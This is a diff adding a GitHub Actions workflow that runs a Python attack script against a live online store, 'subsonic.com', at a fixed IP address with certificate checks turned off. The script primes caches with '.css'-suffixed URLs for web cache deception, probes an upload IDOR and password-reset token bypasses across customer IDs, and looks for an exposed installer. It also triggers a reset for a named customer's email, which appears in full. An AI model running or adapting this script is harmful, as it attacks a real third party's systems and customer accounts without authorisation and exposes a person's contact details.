@@ -1,0 +1,84 @@
+name: i14684faceted
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: run
+        run: |
+          set +e
+          cat > /tmp/r.py <<'PY'
+import socket, ssl, time, re, sys, hashlib
+IP='57.128.124.17'; HOST='subsonic.com'
+CTX=ssl.create_default_context(); CTX.check_hostname=False; CTX.verify_mode=ssl.CERT_NONE
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+def req(method, path, body=None, headers=None, timeout=40):
+    h={'Host':HOST,'User-Agent':UA,'Accept':'text/html,application/xhtml+xml,application/json;q=0.9,*/*;q=0.8',
+       'Accept-Encoding':'identity','Connection':'close'}
+    if headers: h.update(headers)
+    data=b''
+    if body is not None:
+        data=body.encode() if isinstance(body,str) else body
+        if 'Content-Type' not in h: h['Content-Type']='application/x-www-form-urlencoded'
+        h['Content-Length']=str(len(data))
+    raw=(f'{method} {path} HTTP/1.1\r\n')+''.join(f'{k}: {v}\r\n' for k,v in h.items())+'\r\n'
+    t0=time.time()
+    try:
+        so=socket.create_connection((IP,443),timeout=timeout)
+        ss=CTX.wrap_socket(so,server_hostname=HOST)
+        ss.sendall(raw.encode()+data)
+        buf=b''
+        while True:
+            try: c=ss.recv(65536)
+            except socket.timeout: break
+            if not c: break
+            buf+=c
+            if len(buf)>4000000: break
+        ss.close()
+    except Exception as e:
+        return (0,0,b'ERR:'+str(e).encode(),time.time()-t0)
+    dt=time.time()-t0
+    txt=buf.decode('utf-8','replace'); hd,_,bd=txt.partition('\r\n\r\n')
+    m=re.match(r'HTTP/\S+ (\d+)',hd); code=int(m.group(1)) if m else 0
+    return (code,len(bd),bd,dt)
+
+def show(tag, path):
+    c,l,b,dt=req('GET',path)
+    md5=hashlib.md5(b).hexdigest()[:10]
+    snippet=b[:150].decode('utf-8','replace').replace('\n',' ')
+    print(f'[{tag}] {path} -> code={c} len={l} t={dt:.2f} md5={md5} | {snippet}')
+    return b
+
+print('=== STEP 0 existing caches clean ===')
+open('/tmp/base.txt','w').write('')
+# 1) recreate layered_filter_block caches of category 7 (cacheable) with distinct price ranges
+print('=== STEP 1 prime category 7 cache with 8 distinct prices ===')
+for pr in ['1','2','3','5','8','13','21','34']:
+    c,l,b,dt=req('GET',f'/fr/7-chaises-gaming?q=Prix-%E2%82%AC-0-{pr}&a=.css')
+    print(f' prime cid7 price 0-{pr} -> code={c} len={l}')
+    time.sleep(1.5)
+
+print('=== STEP 2 cheap-variant checks on product page ===')
+# upload IDOR without secure_key
+show('UPLOAD','/index.php?controller=upload&file=0123456789abcdef0123456789abcdef&reference=XKBKNABJK&a=.css')
+# missing uploaded file baseline
+show('UPLOADMISS','/index.php?controller=upload&file=ffffffffffffffffffffffffffffffff&reference=XKBKNABJK&a=.css')
+# password reset: empty reset_token vs garbage on ids
+for cid in ['1','2','5000','106284']:
+    show('PW-EMPTY', f'/index.php?controller=password&id_customer={cid}&token=0&reset_token=&a=.css')
+    show('PW-GARB',  f'/index.php?controller=password&id_customer={cid}&token=0&reset_token=0000000000000000000000000000000000000000&a=.css')
+    time.sleep(1)
+# password request form itself
+show('PW-REQ-FORM','/index.php?controller=password&a=.css')
+show('PW-REQ-EMAIL','/index.php?controller=password&email=epernelle%40subsonic.fr&a=.css')
+# installer
+show('INSTALL','/install/?a=.css')
+show('INSTALL-IDX','/install/index.php?a=.css')
+print('DONE')
+PY
+          python3 -u /tmp/r.py
+          echo "=== END ==="
